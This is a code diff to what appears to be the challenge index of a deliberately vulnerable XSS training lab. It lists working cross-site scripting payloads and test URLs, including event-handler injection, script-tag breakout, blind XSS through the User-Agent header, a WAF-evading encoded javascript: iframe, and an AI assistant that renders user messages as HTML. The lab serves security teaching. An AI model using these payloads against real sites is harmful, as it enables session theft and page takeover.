@@ -8,7 +8,7 @@ $base = site_base();
 $rows = [
     ["Legacy search", 'Low is a signature pass; the results line echoes what survives', "get",
      "<img src=x onerror=confirm(1)>",
-     $base . "/echo.php?" . http_build_query(["q" => "<script>alert(1)</script>"])],
+     $base . "/echo.php?" . http_build_query(["q" => "<img src=x onerror=confirm(1)>", "level" => "low"])],
 
     ["Order tracking", '<code>$_SERVER["PHP_SELF"]</code> echoed into a form action', "get",
      'append <code>/x"&gt;&lt;img src=x onerror=alert(1)&gt;</code> to the path',
@@ -20,7 +20,7 @@ $rows = [
 
     ["Product reviews", "Shared text ladder (was <code>addslashes()</code>); Low still misses handlers", "get",
      "<img src=x onerror=confirm(1)>",
-     $base . "/sanitize.php?" . http_build_query(["msg" => "<img src=x onerror=alert(1)>"])],
+     $base . "/sanitize.php?" . http_build_query(["msg" => "<img src=x onerror=confirm(1)>", "level" => "low"])],
 
     ["WAF demo — Level 1", "Blocks <code>&lt;script&gt;</code>, <code>alert()</code>, <code>eval()</code>; no event-handler rule", "get",
      "<svg/onload=confirm(1)>",
@@ -36,15 +36,15 @@ $rows = [
 
     ["Comment box", "Shared text ladder (was a <code>strip_tags()</code> allowlist)", "get",
      "<img src=x onerror=confirm(1)>",
-     $base . "/strip_tags.php?" . http_build_query(["msg" => "<img src=x onerror=alert(1)>"])],
+     $base . "/strip_tags.php?" . http_build_query(["msg" => "<img src=x onerror=confirm(1)>", "level" => "low"])],
 
     ["Contact support", '<code>$_REQUEST</code> merges GET + POST + COOKIE; text ladder runs', "get",
      "<img src=x onerror=confirm(1)>",
-     $base . "/request.php?" . http_build_query(["note" => "<img src=x onerror=alert(1)>"])],
+     $base . "/request.php?" . http_build_query(["note" => "<img src=x onerror=confirm(1)>", "level" => "low"])],
 
     ["Activate account", "<code>onclick</code> from <code>$_GET</code> — click to fire", "click",
      "confirm(1)",
-     $base . "/handler.php?" . http_build_query(["msg" => "alert(1)"])],
+     $base . "/handler.php?" . http_build_query(["msg" => "confirm(1)", "level" => "low"])],
 
     ["Visitor log → Staff console", "Blind XSS: the raw <code>User-Agent</code> is rendered in the staff console", "header",
      "UA: <img src=x onerror=alert(1)>",
@@ -56,7 +56,7 @@ $rows = [
 
     ["Live suggestions", "The query is placed inside an inline <code>&lt;script&gt;</code>; a literal <code>&lt;/script&gt;</code> ends it regardless of JS quoting", "get",
      '</script><img src=x onerror=alert(1)>',
-     $base . "/script.php?" . http_build_query(["q" => '";alert(1);//', "level" => "low"])],
+     $base . "/script.php?" . http_build_query(["q" => '</script><img src=x onerror=alert(1)>', "level" => "low"])],
 
     ["Nova Assistant (max WAF)", "The assistant renders the shopper's message as trusted HTML; the hardest WAF inspects bytes, the browser decodes entities", "ai",
      '<iframe src=javas&#99;ript:parent[&apos;ale&apos;+&apos;rt&apos;](1)>',
